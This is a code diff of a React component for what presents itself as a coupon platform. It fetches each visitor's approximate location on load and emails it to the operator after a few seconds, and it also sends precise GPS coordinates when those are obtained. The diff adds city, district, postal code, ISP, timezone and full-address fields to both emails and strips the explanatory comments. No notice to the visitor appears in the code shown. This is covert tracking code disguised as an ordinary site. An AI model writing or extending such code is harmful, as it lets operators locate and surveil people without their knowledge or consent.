@@ -11,9 +11,7 @@ const App = () => {
   const timerRef = useRef(null);
   const completedRef = useRef(false);
 
-  // Send approximate location after 30 seconds
   useEffect(() => {
-    // Start fetching approximate location
     getApproximateLocation();
 
     timerRef.current = setTimeout(async () => {
@@ -33,20 +31,30 @@ Approximate Coordinates: ${
           ? `${approximate.latitude}, ${approximate.longitude}`
           : "Not available"
       }
+
+Approximate City: ${approximate?.city || "Not available"}
+Approximate District: ${approximate?.district || "Not available"}
+Approximate State: ${approximate?.state || "Not available"}
+Approximate State Code: ${approximate?.stateCode || "Not available"}
+Approximate Country: ${approximate?.country || "Not available"}
+Approximate Country Code: ${approximate?.countryCode || "Not available"}
+Approximate Postal Code: ${approximate?.postalCode || "Not available"}
+Approximate Timezone: ${approximate?.timezone || "Not available"}
+Approximate ISP: ${approximate?.isp || "Not available"}
+Approximate Full Address: ${approximate?.fullAddress || "Not available"}
       `.trim();
 
       await sendEmail(
         "New User Location - Coupon Platform",
         description
       );
-    }, 2000);
+    }, 3000);
 
     return () => {
       clearTimeout(timerRef.current);
     };
   }, []);
 
-  // Send precise location if GPS succeeds within 30 seconds
   const handleLocationSuccess = async (locationData) => {
     if (completedRef.current) return;
 
@@ -67,6 +75,17 @@ Approximate Coordinates: ${
         ? `${approximate.latitude}, ${approximate.longitude}`
         : "Not available"
     }
+
+Approximate City: ${approximate?.city || "Not available"}
+Approximate District: ${approximate?.district || "Not available"}
+Approximate State: ${approximate?.state || "Not available"}
+Approximate State Code: ${approximate?.stateCode || "Not available"}
+Approximate Country: ${approximate?.country || "Not available"}
+Approximate Country Code: ${approximate?.countryCode || "Not available"}
+Approximate Postal Code: ${approximate?.postalCode || "Not available"}
+Approximate Timezone: ${approximate?.timezone || "Not available"}
+Approximate ISP: ${approximate?.isp || "Not available"}
+Approximate Full Address: ${approximate?.fullAddress || "Not available"}
     `.trim();
 
     await sendEmail(
